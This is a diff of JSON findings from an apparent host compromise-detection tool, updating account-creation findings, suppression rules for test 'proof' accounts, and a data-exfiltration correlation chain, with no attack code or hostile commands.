-    "entities": [
-     "account:USER-3-0000"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "when": "2026-12-18T06:59:52",
-      "where": "auth_journal",
-      "text": "new user: name=USER-3-0000, UID=1001, GID=1001, home=/home/USER-3-0000, shell=/bin/bash, from=none"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": "2026-12-18T06:59:52.302688+00:00",
-    "last_seen": "2026-12-18T06:59:52.302688+00:00"
-   }
-  },
-  {
-   "id": "F-78",
+   "id": "F-79",
    "check": "account.log_changes",
    "variant": "created",
    "band": "info",
@@ -2931,21 +2972,49 @@
    "suppressed_by": "proof-USER-4-0000-account",
    "title": "An account or group was changed (from the logs)",
    "from_host": {
-    "summary": "created: USER-4-0000 UID 1000 (before the baseline)",
+    "summary": "created: USER-4-0000 UID 1001 (before the baseline)",
     "entities": [
      "account:USER-4-0000"
     ],
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T06:59:51",
+      "when": "2026-12-20T17:09:24",
       "where": "auth_journal",
-      "text": "new user: name=USER-4-0000, UID=1000, GID=968, home=/home/USER-4-0000, shell=/bin/sh, from=none"
+      "text": "new user: name=USER-4-0000, UID=1001, GID=1001, home=/home/USER-4-0000, shell=/bin/bash, from=none"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T06:59:51.660926+00:00",
-    "last_seen": "2026-12-18T06:59:51.660926+00:00"
+    "first_seen": "2026-12-20T17:09:24.167029+00:00",
+    "last_seen": "2026-12-20T17:09:24.167029+00:00"
+   }
+  },
+  {
+   "id": "F-80",
+   "check": "account.log_changes",
+   "variant": "created",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": "proof-USER-5-0000-account",
+   "title": "An account or group was changed (from the logs)",
+   "from_host": {
+    "summary": "created: USER-5-0000 UID 1000 (before the baseline)",
+    "entities": [
+     "account:USER-5-0000"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "when": "2026-12-20T17:09:23",
+      "where": "auth_journal",
+      "text": "new user: name=USER-5-0000, UID=1000, GID=968, home=/home/USER-5-0000, shell=/bin/sh, from=none"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": "2026-12-20T17:09:23.322926+00:00",
+    "last_seen": "2026-12-20T17:09:23.322926+00:00"
    }
   }
  ],
@@ -2968,6 +3037,15 @@
     "F-26"
    ],
    "account": "http"
+  },
+  {
+   "chain": "data-gathered-sent",
+   "title": "A large archive in a scratch place, and a transfer tool talking out, by one account",
+   "findings": [
+    "F-63",
+    "F-64"
+   ],
+   "account": "USER-3-0000"
   }
  ],
  "whitelist_rules": [
@@ -2983,23 +3061,23 @@
    "expires": "never"
   },
   {
-   "id": "proof-USER-3-0000-account",
-   "layer": "host HOST-1-0000",
-   "match": {
-    "check": "account.log_changes",
-    "account": "USER-3-0000"
-   },
-   "reason": "The proof creates USER-3-0000 to give the persistence modules something to find.",
-   "expires": "never"
-  },
-  {
    "id": "proof-USER-4-0000-account",
    "layer": "host HOST-1-0000",
    "match": {
     "check": "account.log_changes",
     "account": "USER-4-0000"
    },
-   "reason": "The proof creates the USER-4-0000 account, as docs/USER-4-0000-account.md sets it up.",
+   "reason": "The proof creates USER-4-0000 to give the persistence modules something to find.",
+   "expires": "never"
+  },
+  {
+   "id": "proof-USER-5-0000-account",
+   "layer": "host HOST-1-0000",
+   "match": {
+    "check": "account.log_changes",
+    "account": "USER-5-0000"
+   },
+   "reason": "The proof creates the USER-5-0000 account, as docs/USER-5-0000-account.md sets it up.",
    "expires": "never"
   }
  ],
@@ -3010,6 +3088,8 @@
  },
  "address_kinds": {
   "IP-1-0000": "link-local",
-  "IP-2-0000": "private or reserved"
+  "IP-2-0000": "private or reserved",
+  "IP-3-0000": "private or reserved",
+  "IP-4-0000": "private or reserved"
  }
 }
